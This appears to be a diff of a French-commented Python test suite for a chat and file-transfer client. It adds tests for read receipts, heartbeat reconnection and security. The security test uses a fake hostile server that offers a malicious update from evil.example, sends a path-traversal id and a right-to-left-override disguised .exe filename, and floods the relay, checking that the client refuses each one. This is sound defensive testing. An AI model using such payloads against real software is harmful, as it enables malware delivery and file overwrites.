@@ -153,9 +153,9 @@ def fake_send(oid, stop=None):
     return m["offset"], wait(qb, lambda m: m["t"] == "progress" and m["id"] == oid and m["state"] in ("fail", "done"))
 
 
-off1, m = fake_send("cut1", stop=3_000_000)
+off1, m = fake_send("c" * 32, stop=3_000_000)  # ids au format réel (32 hex) : le serveur refuse les autres
 assert off1 == 0 and m["state"] == "fail" and os.path.getsize(cut + ".part") == 3_000_000
-off2, m = fake_send("cut2")
+off2, m = fake_send("d" * 32)
 assert off2 == 3_000_000 and m["state"] == "done", (off2, m)
 assert open(cut, "rb").read() == data and not os.path.exists(cut + ".part")
 print("coupure à 30 % puis reprise à l'octet 3 000 000, fichier identique : OK")
@@ -188,4 +188,90 @@ m = wait(qb, lambda m: m["t"] == "progress" and m["state"] in ("done", "fail"), 
 assert m["state"] == "done" and sha(src) == sha(dst2), m
 p2p.candidates = real
 print("direct impossible -> repli sur le serveur : OK")
+
+# 7. accusé de lecture
+mid = a.chat("Bob", "tu as vu ?")
+m = wait(qb, lambda m: m["t"] == "chat" and m.get("mid") == mid)
+b.seen("Alice", [mid, "pas-un-id"])
+m = wait(qa, lambda m: m["t"] == "seen")
+assert m["from"] == "Bob" and m["ids"] == [mid], m
+print("accusé de lecture « Vu » : OK")
+
+# 8. sécurité
+import json
+import socket
+import threading
+import update
+
+fake = socket.create_server(("127.0.0.1", 0))
+
+
+def fake_srv():
+    """Faux serveur pirate : essaie d'imposer une mise à jour et des ordres locaux."""
+    s, _ = fake.accept()
+    transfert.read_line_raw(s)
+    for obj in ({"t": "welcome", "nick": "x"}, {"t": "update", "tag": "v9", "url": "http://evil.example/x.exe"},
+                {"t": "retarget", "to": ["evil.example", 1]}, {"t": "quit"}, {"t": "offer", "id": "../../x", "size": 1},
+                {"t": "chat", "from": "z", "text": "fin"}):
+        s.sendall((json.dumps(obj) + "\n").encode())
+    time.sleep(3)
+    s.close()
+
+
+threading.Thread(target=fake_srv, daemon=True).start()
+qf, got = queue.Queue(), []
+victim = Client("127.0.0.1", fake.getsockname()[1], "victime", qf.put)
+wait(qf, lambda m: got.append(m["t"]) or m["t"] == "chat")
+assert not {"update", "retarget", "quit", "offer"} & set(got), got
+victim.close()
+try:
+    update.install("http://evil.example/x.exe")
+    raise AssertionError("mise à jour hors GitHub acceptée")
+except OSError:
+    pass
+assert transfert.safe_file_name("../../photo\u202egpj.exe") == "photogpj.exe"
+assert transfert.is_dangerous("photogpj.exe") and not transfert.is_dangerous("photo.jpg")
+s = socket.create_connection(("127.0.0.1", relay.port))
+transfert.send_json(s, {"t": "hello", "nick": "pirate"})
+try:
+    s.sendall(b"x" * (transfert.MAX_LINE + 10))  # message géant : connexion coupée, le serveur continue
+except OSError:
+    pass
+s.settimeout(10)
+try:
+    while s.recv(65536):
+        pass
+except (ConnectionError, socket.timeout) as e:
+    assert not isinstance(e, socket.timeout), "connexion pirate pas fermée"
+s.close()
+a.chat("Bob", "toujours là")
+wait(qb, lambda m: m["t"] == "chat" and m["text"] == "toujours là")
+oid = a.offer("Personne", src)
+wait(qa, lambda m: m["t"] == "gone" and m["id"] == oid)
+assert oid not in relay.offers  # pas de tuyau ouvert vers un absent
+print("faux serveur ignoré, mise à jour pirate refusée, nom déguisé nettoyé, message géant sans effet : OK")
+
+# 9. battement de cœur : une ligne morte (sans fermeture) est détectée et on se reconnecte
+transfert.KA_EVERY, transfert.KA_DEAD = 0.3, 1.5
+qk = queue.Queue()
+kev = Client("127.0.0.1", relay.port, "Kevin", qk.put)
+time.sleep(1.2)
+assert kev.ka_ok, "le serveur ne répond pas aux battements"
+dead = socket.create_server(("127.0.0.1", 0))
+
+
+def dead_srv():
+    s, _ = dead.accept()
+    f = s.makefile("rb")
+    f.readline()  # hello
+    f.readline()  # 1er battement
+    s.sendall(b'{"t": "ka"}\n')
+    time.sleep(30)  # puis plus rien, sans fermer : comme un tunnel mort
+
+
+threading.Thread(target=dead_srv, daemon=True).start()
+qd = queue.Queue()
+Client("127.0.0.1", dead.getsockname()[1], "x", qd.put)
+wait(qd, lambda m: m["t"] == "disconnected", 10)
+print("battement de cœur : ligne morte détectée -> reconnexion : OK")
 print("Tous les tests passent.")
